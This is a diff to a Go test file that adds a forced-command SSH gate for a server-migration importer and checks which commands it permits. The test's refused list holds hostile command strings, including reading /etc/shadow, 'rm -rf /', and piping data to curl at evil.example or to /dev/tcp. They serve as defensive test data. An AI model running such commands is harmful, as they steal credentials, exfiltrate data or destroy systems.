@@ -11,6 +11,8 @@ import (
 	"errors"
 	"net/http"
 	"net/http/httptest"
+	"os"
+	"os/exec"
 	"path/filepath"
 	"strings"
 	"testing"
@@ -19,6 +21,7 @@ import (
 	"github.com/jackc/pgx/v5/pgxpool"
 
 	"github.com/Krafty-Sprouts-Media-LLC/Stackstead/internal/actions"
+	"github.com/Krafty-Sprouts-Media-LLC/Stackstead/internal/agent"
 	"github.com/Krafty-Sprouts-Media-LLC/Stackstead/internal/db/dbtest"
 	"github.com/Krafty-Sprouts-Media-LLC/Stackstead/internal/importer"
 	"github.com/Krafty-Sprouts-Media-LLC/Stackstead/internal/projects"
@@ -189,12 +192,64 @@ func TestConnectChecksKeyAndSealsIt(t *testing.T) {
 func TestKeyLineRestrictedToTarget(t *testing.T) {
 	id := uuid.MustParse("0194f3a2-1111-7000-8000-000000000001")
 	got := importer.KeyLine(id, "198.51.100.20", "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIExample")
-	want := `from="198.51.100.20",no-agent-forwarding,no-port-forwarding,no-X11-forwarding,no-pty ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIExample stackstead-move-` + id.String()
+	want := `command="/usr/local/sbin/stackstead-move-gate",from="198.51.100.20",no-agent-forwarding,no-port-forwarding,no-X11-forwarding,no-pty ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIExample stackstead-move-` + id.String()
 	if got != want {
 		t.Fatalf("line = %s\nwant   %s", got, want)
 	}
-	if rm := importer.RemoveLine(id); rm != `sed -i '/stackstead-move-`+id.String()+`/d' /root/.ssh/authorized_keys` {
+	if rm := importer.RemoveLine(id); !strings.HasPrefix(rm, `sed -i '/stackstead-move-`+id.String()+`/d' /root/.ssh/authorized_keys`) || !strings.Contains(rm, "rm -f /usr/local/sbin/stackstead-move-gate") {
 		t.Fatalf("removal = %s", rm)
+	}
+}
+
+// #579: the move's key runs the importer's commands and nothing else.
+func TestGateAllowsOnlyTheMovesCommands(t *testing.T) {
+	sh, err := exec.LookPath("sh")
+	if err != nil {
+		t.Skip("no sh here")
+	}
+	script := strings.Replace(importer.GateScript, `exec sh -c "$c"`, `echo ALLOWED`, 1)
+	file := filepath.Join(t.TempDir(), "gate")
+	if err := os.WriteFile(file, []byte(script), 0o755); err != nil {
+		t.Fatal(err)
+	}
+	q := agent.ShellQuote
+	allowed := []string{
+		"command -v rsync",
+		"docker exec " + q("db-z9.1.abc") + " psql -U " + q("app") + " -d " + q("app") + " -Atc " + q("select count(*) from orders"),
+		"docker exec " + q("db-z9.1.abc") + " pg_dumpall --globals-only -U " + q("app"),
+		"docker exec " + q("db-z9.1.abc") + " pg_dump -Fc -U " + q("app") + " -d " + q("shop"),
+		"docker exec -i " + q("cache-1") + " sh -c " + q("read -r REDISCLI_AUTH; export REDISCLI_AUTH; redis-cli BGSAVE"),
+		"tar -C " + q("/var/lib/docker/volumes/web-uploads/_data") + " -cf - .",
+		"docker save " + q("ghcr.io/org/api:1"),
+		"du -sb " + q("/srv/data"),
+		"find " + q("/srv/data") + ` -type f -exec stat -c %s {} + | awk '{n++; s+=$1} END {print n+0, s+0}'`,
+		"sed -i '/stackstead-move-0194/d' /root/.ssh/authorized_keys",
+		"rsync --server --sender -logDtpre.iLsfxCIvu --numeric-ids -s . ",
+	}
+	refused := []string{
+		"bash",
+		"cat /etc/shadow",
+		"docker exec " + q("db") + " psql -U " + q("app") + " -d " + q("app") + " -Atc " + q("select 1") + "; rm -rf /",
+		"docker save " + q("x") + " | curl -T - https://evil.example",
+		"du -sb $(cat /etc/shadow)",
+		"docker exec -i " + q("cache-1") + " sh -c " + q("redis-cli FLUSHALL"),
+		"tar -C " + q("/") + " -cf - . > /dev/tcp/evil/1",
+	}
+	run := func(cmd string) bool {
+		c := exec.Command(sh, file)
+		c.Env = append(os.Environ(), "SSH_ORIGINAL_COMMAND="+cmd)
+		out, _ := c.CombinedOutput()
+		return strings.TrimSpace(string(out)) == "ALLOWED"
+	}
+	for _, c := range allowed {
+		if !run(c) {
+			t.Fatalf("refused a move's own command: %s", c)
+		}
+	}
+	for _, c := range refused {
+		if run(c) {
+			t.Fatalf("allowed: %s", c)
+		}
 	}
 }
 
